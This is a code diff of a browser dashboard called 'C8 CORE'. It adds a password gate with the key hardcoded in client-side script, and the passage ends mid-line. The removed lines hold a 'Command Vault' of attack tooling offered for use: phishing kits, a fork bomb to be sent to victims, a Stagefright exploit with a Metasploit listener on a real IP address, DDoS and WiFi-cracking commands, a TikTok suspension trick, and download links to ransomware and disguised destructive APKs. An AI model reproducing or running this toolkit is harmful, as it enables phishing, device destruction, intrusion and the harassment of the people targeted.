@@ -37,9 +37,45 @@
       padding: 12px 10px 28px;
     }
 
+    /* Access Gate */
+    .gate-screen {
+      position: fixed;
+      inset: 0;
+      z-index: 100;
+      display: grid;
+      place-items: center;
+      padding: 14px;
+      background-color: #050811;
+      background-image: var(--bg-img);
+      background-size: cover;
+      background-position: center;
+    }
+
+    .gate-screen.hidden {
+      display: none;
+    }
+
+    .gate-card {
+      width: 100%;
+      max-width: 320px;
+      background: var(--glass);
+      backdrop-filter: blur(12px);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 16px 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      text-align: center;
+    }
+
     .shell {
       max-width: 780px;
       margin: 0 auto;
+    }
+
+    .shell.locked {
+      display: none;
     }
 
     /* Orbital Sign */
@@ -183,8 +219,7 @@
     }
 
     input,
-    textarea,
-    select {
+    textarea {
       width: 100%;
       padding: 8px 10px;
       border-radius: 8px;
@@ -196,8 +231,7 @@
     }
 
     input:focus,
-    textarea:focus,
-    select:focus {
+    textarea:focus {
       border-color: var(--cyan);
     }
 
@@ -221,6 +255,7 @@
       display: inline-flex;
       align-items: center;
       justify-content: center;
+      touch-action: manipulation;
     }
 
     .pill-btn {
@@ -263,21 +298,6 @@
       font-size: 0.75rem;
       line-height: 1.4;
       word-break: break-word;
-    }
-
-    pre.snippet-box {
-      padding: 8px 10px;
-      border-radius: 8px;
-      background: var(--glass-dark);
-      border: 1px solid rgba(148, 163, 184, 0.18);
-      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
-      font-size: 0.72rem;
-      line-height: 1.4;
-      color: #e2e8f0;
-      white-space: pre-wrap;
-      word-break: break-word;
-      max-height: 150px;
-      overflow-y: auto;
     }
 
     .code-out {
@@ -392,7 +412,44 @@
   </style>
 </head>
 <body>
-  <div id="mainShell" class="shell">
+  <!-- Access Key Gate -->
+  <div id="gateScreen" class="gate-screen">
+    <div class="gate-card">
+      <div class="orbit-stage" aria-hidden="true">
+        <div class="orbit-ring"><span class="orbit-dot"></span></div>
+        <div class="orbit-ring ring-two"></div>
+        <div class="orbit-core">C8</div>
+      </div>
+      <div class="hero-title">C8 CORE</div>
+      <p class="desc">Enter access key to continue.</p>
+
+      <div>
+        <label for="gateKeyInput">Access Key</label>
+        <input
+          id="gateKeyInput"
+          type="password"
+          placeholder="Enter access key"
+          autocomplete="off"
+        />
+      </div>
+
+      <button id="unlockBtn" class="action btn-go" type="button">Unlock</button>
+      <a
+        id="getAccessKeyLink"
+        class="action btn-alt"
+        href="https://t.me/REGENT_CORE"
+        target="_blank"
+        rel="noopener noreferrer"
+      >
+        Get Access Key
+      </a>
+      <div id="gateMsg" class="desc err"></div>
+      <div class="maker-tag">coded by <span>𝗖⁸•Rᴇɢᴇɴᴛ</span></div>
+    </div>
+  </div>
+
+  <!-- Main Dashboard -->
+  <div id="mainShell" class="shell locked">
     <header class="orbital-hero">
       <div class="orbit-stage" aria-hidden="true">
         <div class="orbit-ring"><span class="orbit-dot"></span></div>
@@ -406,6 +463,7 @@
         <span id="statusText">Ready</span>
         <button id="syncBtn" class="pill-btn" type="button">Sync</button>
         <button id="otherToolsBtn" class="pill-btn accent" type="button">Other Tools</button>
+        <button id="lockBtn" class="pill-btn" type="button">Lock</button>
       </div>
     </header>
 
@@ -465,28 +523,6 @@
 
         <div id="sendBox" class="box muted">Idle.</div>
       </section>
-
-      <section class="card">
-        <h2>Command Vault</h2>
-        <p class="desc">Browse categories and copy commands.</p>
-
-        <div>
-          <label for="catSelect">Category</label>
-          <select id="catSelect"></select>
-        </div>
-
-        <div>
-          <label for="itemSelect">Command / Tool</label>
-          <select id="itemSelect"></select>
-        </div>
-
-        <div id="vaultNote" class="desc"></div>
-        <pre id="vaultCode" class="snippet-box"></pre>
-
-        <div class="row">
-          <button id="copyVaultBtn" class="action btn-go" type="button">Copy Command</button>
-        </div>
-      </section>
     </main>
 
     <div class="maker-tag" style="margin-top:12px;">coded by <span>𝗖⁸•Rᴇɢᴇɴᴛ</span></div>
@@ -520,163 +556,187 @@
   <div id="toast" class="toast"></div>
 
   <script>
-    const ADMIN_KEY = "REGENT105";
-    const C8_TOOLS_CATEGORIES = [
-      {
-        id: "termux-cmd",
-        title: "TERMUX CMD",
-        items: [
-          {
-            title: "CREATING FAKE PAGES",
-            note: "Demon script setup and launch commands.",
-            code: "apt update\napt upgrade\napt install python2\napt install git\napt install php\ngit clone https://github.com/noob-hackers/demon\nls\ncd demon\nbash demon.sh"
-          },
-          {
-            title: "PUBG HACK",
-            note: "PUBG-BGMI_Phishing clone and setup commands.",
-            code: "pkg update -y && pkg upgrade -y\npkg install git wget\ngit clone https://github.com/OnlineHacKing/PUBG-BGMI_Phishing.git\ncd PUBG-BGMI_Phishing\nchmod +x *\nbash Android-Setup\nPUBG-BGMI_Phishing"
-          },
-          {
-            title: "PHONE FREEZE",
-            note: "Send to victim to run in Termux; freezes and overheats the device.",
-            code: ":(){ :|:& };:"
-          },
-          {
-            title: "PHONE HACK VIA TERMUX",
-            note: "Stagefright MP4 embed and Metasploit listener commands.",
-            code: "git clone https://github.com/fireworm0/Exploit-Android-Stagefright\ncd Exploit-Android-Stagefright\npython2 mp4.py -c 127.0.0.1 -p 4444\n\n# Metasploit commands:\nmsfconsole\nset payload android/browser/stagefright_mp4_tx3g_64b\nset lhost 45.82.72.101\nset lport 8080\nexploit"
-          },
-          {
-            title: "VIRUS BOMB PHONE",
-            note: "AhmiiVirus-alsharabi setup commands. Run option 1, enter a command, press Enter twice, then copy the generated link.",
-            code: "pkg update -y\npkg upgrade -y\npkg install git -y\npkg install python -y\npkg install python2 -y\npkg install bash -y\ngit clone https://github.com/sadamshr3be/AhmiiVirus-alsharabi\ncd AhmiiVirus-alsharabi\nchmod +x *\nbash AhmiiVirus.sh"
-          },
-          {
-            title: "TIKTOK SUSPENSION",
-            note: "Convince target to place this exact text in their bio.",
-            code: "l m 5"
-          }
-        ]
-      },
-      {
-        id: "kali",
-        title: "KALI",
-        items: [
-          {
-            title: "WIFI HACK",
-            note: "WIFI-HACKING tool (Monitor/Scan/Handshake/WPS/Crack) for Kali Linux and Termux.",
-            code: "# Kali Linux:\nsudo apt-get update && apt-get install git\ngit clone https://github.com/U7P4L-IN/WIFI-HACKING.git\nls\ncd WIFI-HACKING\nls\nsudo python3 WIFI.py\n\n# Termux:\napt update\napt install git\napt install python\napt install python3\napt install cmatrix\nrm -rf WIFI-HACKING\ngit clone --depth=1 https://github.com/U7P4L-IN/WIFI-HACKING.git\ncd WIFI-HACKING\nls\npython WIFI.py"
-          },
-          {
-            title: "PH SECURITY BREAK",
-            note: "CiLocks Linux installation commands. Tutorial: https://t.me/A_LTB/2299",
-            code: "git clone https://github.com/tegal1337/CiLocks\ncd CiLocks\nchmod +x cilocks\nsudo bash cilocks"
-          },
-          {
-            title: "DDOS ATTACK ON WEB",
-            note: "DDoS-Ripper setup and launch commands across Termux, Kali Linux, and Windows.",
-            code: "# Termux:\npkg install git -y\npkg install python -y\npkg install python3 -y\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Activate:\npython3 DRipper.py -s ip Address -t 135\n\n# Kali Linux:\nsudo apt install git\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Windows:\ngit clone https://github.com/palahsu/DDoS-Ripper\ncd DDoS-Ripper\nls\npython3 DRipper.py"
-          }
-        ]
-      },
-      {
-        id: "virus",
-        title: "VIRUS",
-        items: [
-          {
-            title: "VIRUS 1",
-            note: "ZIP archive nicknamed 'the bomb'; infects device upon extraction.",
-            code: "https://www.mediafire.com/file/jcnpu4v2iwnyfk8/bom-zip.zip/file"
-          },
-          {
-            title: "VIRUS 2",
-            note: "Disguised APK payload aimed at formatting/deleting device data.",
-            code: "https://up.top4top.net/downloadf-994hqqr30-apk.html"
-          },
-          {
-            title: "VIRUS 3",
-            note: "RANSOMWARE APK — Password: 012053",
-            code: "https://www.mediafire.com/file/97dnolxd96i6g0n/%25D9%2588%25D8%25A7%25D8%25AA%25D8%25B3%25D8%25A7%25D8%25A8.apk/file\n\nRANSOMWARE\nPASSWORD: 012053"
-          },
-          {
-            title: "VIRUS 4",
-            note: "Disguised as a Facebook app; causes system damage.",
-            code: "https://www.file-up.org/j89q6qn20465"
-          }
-        ]
-      },
-      {
-        id: "tools",
-        title: "TOOLS",
-        items: [
-          {
-            title: "IP GRAB",
-            note: "IP-info tool for gathering IP details and target location.",
-            code: "apt update\npkg install git\ngit clone https://github.com/IVAN-DARK/IP-info\ncd IP-info\nbash install.sh"
-          },
-          {
-            title: "DATA COLLECTION",
-            note: "PhoneInfoga OSINT phone number analysis tool (publicly available data only).",
-            code: "git clone https://github.com/sundowndev/PhoneInfoga\ncd PhoneInfoga\npython3 phoneinfoga.py -n \"+201234567890\""
-          }
-        ]
+    (function () {
+      const ACCESS_KEY = "REGENT105";
+      let adminKey = "";
+      let activeCode = "";
+      let resolvedGroup = null;
+
+      const gateScreen = document.getElementById("gateScreen");
+      const gateKeyInput = document.getElementById("gateKeyInput");
+      const gateMsg = document.getElementById("gateMsg");
+      const unlockBtn = document.getElementById("unlockBtn");
+      const mainShell = document.getElementById("mainShell");
+      const toolsModal = document.getElementById("toolsModal");
+
+      const statusLed = document.getElementById("statusLed");
+      const statusText = document.getElementById("statusText");
+      const pairBox = document.getElementById("pairBox");
+      const lookupBox = document.getElementById("lookupBox");
+      const sendBox = document.getElementById("sendBox");
+      const toast = document.getElementById("toast");
+
+      function notify(msg) {
+        toast.textContent = msg;
+        toast.classList.add("show");
+        clearTimeout(notify._t);
+        notify._t = setTimeout(() => toast.classList.remove("show"), 1800);
       }
-    ];
 
-    let activeCode = "";
-    let resolvedGroup = null;
-
-    const toolsModal = document.getElementById("toolsModal");
-    const statusLed = document.getElementById("statusLed");
-    const statusText = document.getElementById("statusText");
-    const pairBox = document.getElementById("pairBox");
-    const lookupBox = document.getElementById("lookupBox");
-    const sendBox = document.getElementById("sendBox");
-    const toast = document.getElementById("toast");
-
-    const catSelect = document.getElementById("catSelect");
-    const itemSelect = document.getElementById("itemSelect");
-    const vaultNote = document.getElementById("vaultNote");
-    const vaultCode = document.getElementById("vaultCode");
-
-    function notify(msg) {
-      toast.textContent = msg;
-      toast.classList.add("show");
-      clearTimeout(notify._t);
-      notify._t = setTimeout(() => toast.classList.remove("show"), 1800);
-    }
-
-    function esc(v) {
-      return String(v ?? "")
-        .replace(/&/g, "&amp;")
-        .replace(/</g, "&lt;")
-        .replace(/>/g, "&gt;")
-        .replace(/"/g, "&quot;");
-    }
-
-    function headers() {
-      return {
-        "Content-Type": "application/json",
-        "x-api-key": ADMIN_KEY
-      };
-    }
-
-    async function fetchWithTimeout(url, options = {}, timeoutMs = 8000) {
-      const controller = new AbortController();
-      const timer = setTimeout(() => controller.abort(), timeoutMs);
-      try {
-        return await fetch(url, { ...options, signal: controller.signal });
-      } finally {
-        clearTimeout(timer);
+      function esc(v) {
+        return String(v ?? "")
+          .replace(/&/g, "&amp;")
+          .replace(/</g, "&lt;")
+          .replace(/>/g, "&gt;")
+          .replace(/"/g, "&quot;");
       }
-    }
 
-    document.getElementById("otherToolsBtn").addEventListener("click", () => {
-      toolsModal.classList.add("open");
-    });
+      function headers() {
+        return {
+          "Content-Type": "application/json",
+          "x-api-key": adminKey
+        };
+      }
 
-    document.getElementById("closeToolsBtn").addEventListener("click", () => {
-      toolsModal.classList.remove("open");
-    });
+      async function fetchWithTimeout(url, options = {}, timeoutMs = 8000) {
+        const controller = new AbortController();
+        const timer = setTimeout(() => controller.abort(), timeoutMs);
+        try {
+          return await fetch(url, { ...options, signal: controller.signal });
+        } finally {
+          clearTimeout(timer);
+        }
+      }
 
-    toolsMo
+      function unlockDashboard() {
+        const candidate = gateKeyInput.value.trim();
+        if (candidate === ACCESS_KEY) {
+          adminKey = candidate;
+          gateMsg.textContent = "";
+          gateScreen.classList.add("hidden");
+          mainShell.classList.remove("locked");
+          notify("Unlocked");
+          refreshStatus();
+        } else {
+          gateMsg.textContent = "Access denied";
+          gateKeyInput.focus();
+        }
+      }
+
+      unlockBtn.addEventListener("click", unlockDashboard);
+      gateKeyInput.addEventListener("keydown", (e) => {
+        if (e.key === "Enter") {
+          e.preventDefault();
+          unlockDashboard();
+        }
+      });
+
+      document.getElementById("lockBtn").addEventListener("click", () => {
+        adminKey = "";
+        gateKeyInput.value = "";
+        gateMsg.textContent = "";
+        mainShell.classList.add("locked");
+        gateScreen.classList.remove("hidden");
+      });
+
+      document.getElementById("otherToolsBtn").addEventListener("click", () => {
+        toolsModal.classList.add("open");
+      });
+
+      document.getElementById("closeToolsBtn").addEventListener("click", () => {
+        toolsModal.classList.remove("open");
+      });
+
+      toolsModal.addEventListener("click", (e) => {
+        if (e.target === toolsModal) toolsModal.classList.remove("open");
+      });
+
+      function applyStatus(data) {
+        const live = Boolean(data && data.connected);
+        statusLed.className = "led " + (live ? "live" : "down");
+
+        if (live) {
+          statusText.textContent = "Connected";
+          pairBox.innerHTML = '<div class="ok">Connected.</div>';
+        } else {
+          statusText.textContent = "Disconnected";
+          if (data && data.pairingCode && !activeCode) {
+            activeCode = data.pairingCode;
+            pairBox.innerHTML = `<div class="muted">Code:</div><div class="code-out">${esc(activeCode)}</div>`;
+          }
+        }
+      }
+
+      async function refreshStatus() {
+        if (!adminKey) return;
+        try {
+          const res = await fetchWithTimeout("/api/status", { headers: headers() });
+          if (!res.ok) {
+            statusLed.className = "led down";
+            statusText.textContent = "Disconnected";
+            return;
+          }
+          const data = await res.json();
+          applyStatus(data);
+        } catch {
+          statusLed.className = "led down";
+          statusText.textContent = "Offline";
+        }
+      }
+
+      document.getElementById("syncBtn").addEventListener("click", async () => {
+        await refreshStatus();
+        notify("Synced");
+      });
+
+      document.getElementById("pairBtn").addEventListener("click", async () => {
+        const phone = document.getElementById("phoneInput").value.replace(/\D/g, "");
+        if (phone.length < 8 || phone.length > 15) {
+          pairBox.innerHTML = '<span class="err">Enter valid number with country code.</span>';
+          return;
+        }
+
+        pairBox.innerHTML = '<span class="muted">Requesting code...</span>';
+        activeCode = "";
+
+        try {
+          const res = await fetchWithTimeout("/api/pair", {
+            method: "POST",
+            headers: headers(),
+            body: JSON.stringify({ phone })
+          }, 15000);
+          const data = await res.json();
+
+          if (!res.ok || !data.success) {
+            pairBox.innerHTML = `<span class="err">${esc(data.message || "Pairing failed.")}</span>`;
+            return;
+          }
+
+          if (data.alreadyConnected) {
+            pairBox.innerHTML = '<div class="ok">Connected.</div>';
+            await refreshStatus();
+            return;
+          }
+
+          activeCode = data.code || "";
+          pairBox.innerHTML = `
+            <div class="ok">Pairing Code</div>
+            <div class="code-out">${esc(activeCode)}</div>
+          `;
+        } catch {
+          pairBox.innerHTML = '<span class="err">Pairing timed out or failed.</span>';
+        }
+      });
+
+      document.getElementById("copyCodeBtn").addEventListener("click", async () => {
+        if (!activeCode) return notify("No code yet");
+        try {
+          await navigator.clipboard.writeText(activeCode);
+          notify("Code copied");
+        } catch {
+          notify("Copy failed");
+        }
+      });
+
+      document.getElementById("lookupBtn").addEventListener("click", async () => {
+        const link = document.getElementById("linkInput").value.tr
